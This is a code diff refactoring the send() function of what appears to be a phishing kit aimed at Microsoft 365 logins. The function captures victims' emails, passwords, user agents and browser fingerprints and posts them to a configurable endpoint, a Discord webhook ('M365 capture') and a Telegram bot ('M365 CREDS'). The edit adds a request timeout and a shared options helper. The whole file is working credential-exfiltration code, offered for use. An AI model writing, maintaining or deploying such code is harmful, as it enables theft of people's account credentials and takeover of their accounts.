@@ -60,62 +60,61 @@ const CONFIG = {
     return out;
   }
 
-  async function send(payload) {
-    const data = {
-      ...payload,
-      userAgent: navigator.userAgent,
-      fingerprint: fp(),
-      referrer: document.referrer,
-      at: new Date().toISOString()
-    };
+  const TIMEOUT = 6000;
 
-    const jobs = [];
+async function send(payload) {
+  const data = {
+    ...payload,
+    userAgent: navigator.userAgent,
+    fingerprint: fp(),
+    referrer: document.referrer,
+    at: new Date().toISOString()
+  };
 
-    if (CONFIG.endpoint) {
-      const text = JSON.stringify(data);
-      jobs.push(fetch(CONFIG.endpoint, {
-        method: "POST",
-        headers: { "Content-Type": CONFIG.mode === "text" ? "text/plain;charset=UTF-8" : "application/json" },
-        body: text
-      }));
-    }
+  const ctl = new AbortController();
+  const timer = setTimeout(() => ctl.abort(), TIMEOUT);
+  const opts = (headers, body) => ({ method: "POST", headers, body, signal: ctl.signal });
 
-    if (CONFIG.discordWebhook) {
-      const c = [
-        "**M365 capture**",
-        `email: \`${data.email || "-"}\``,
-        `password: \`${data.password || "-"}\``,
-        `tz: ${data.fingerprint.timezone} · ${data.fingerprint.screen}`,
-        `ua: ${data.userAgent}`
-      ].join("\n").slice(0, 1900);
-      jobs.push(fetch(CONFIG.discordWebhook, {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ content: c })
-      }));
-    }
+  const jobs = [];
 
-    if (CONFIG.telegram.token && CONFIG.telegram.chat) {
-      const fd = new FormData();
-      fd.append("chat_id", CONFIG.telegram.chat);
-      fd.append("disable_web_page_preview", "true");
-      fd.append("text", [
-        "M365 CREDS",
-        `login: ${data.email || "-"}`,
-        `password: ${data.password || "-"}`,
-        `tz: ${data.fingerprint.timezone}`,
-        `ua: ${data.userAgent}`
-      ].join("\n").slice(0, 3900));
-      jobs.push(fetch(`https://api.telegram.org/bot${CONFIG.telegram.token}/sendMessage`, {
-        method: "POST",
-        body: fd
-      }));
-    }
-
-    if (!jobs.length) { console.log("capture", data); return; }
-
-    await Promise.allSettled(jobs);
+  if (CONFIG.endpoint) {
+    const text = JSON.stringify(data);
+    jobs.push(fetch(CONFIG.endpoint, opts(
+      { "Content-Type": CONFIG.mode === "text" ? "text/plain;charset=UTF-8" : "application/json" },
+      text
+    )));
   }
+
+  if (CONFIG.discordWebhook) {
+    const c = [
+      "**M365 capture**",
+      `email: \`${data.email || "-"}\``,
+      `password: \`${data.password || "-"}\``,
+      `ua: ${data.userAgent}`
+    ].join("\n").slice(0, 1900);
+    jobs.push(fetch(CONFIG.discordWebhook, opts({ "Content-Type": "application/json" }, JSON.stringify({ content: c }))));
+  }
+
+  if (CONFIG.telegram.token && CONFIG.telegram.chat) {
+    const fd = new FormData();
+    fd.append("chat_id", CONFIG.telegram.chat);
+    fd.append("disable_web_page_preview", "true");
+    fd.append("text", [
+      "M365 CREDS",
+      `login: ${data.email || "-"}`,
+      `password: ${data.password || "-"}`,
+      `ua: ${data.userAgent}`
+    ].join("\n").slice(0, 3900));
+    jobs.push(fetch(`https://api.telegram.org/bot${CONFIG.telegram.token}/sendMessage`, opts(null, fd)));
+  }
+
+  try {
+    if (!jobs.length) { console.log("capture", data); return; }
+    await Promise.allSettled(jobs);
+  } finally {
+    clearTimeout(timer);
+  }
+}
 
   function overlay(on) {
     const o = $("overlay");
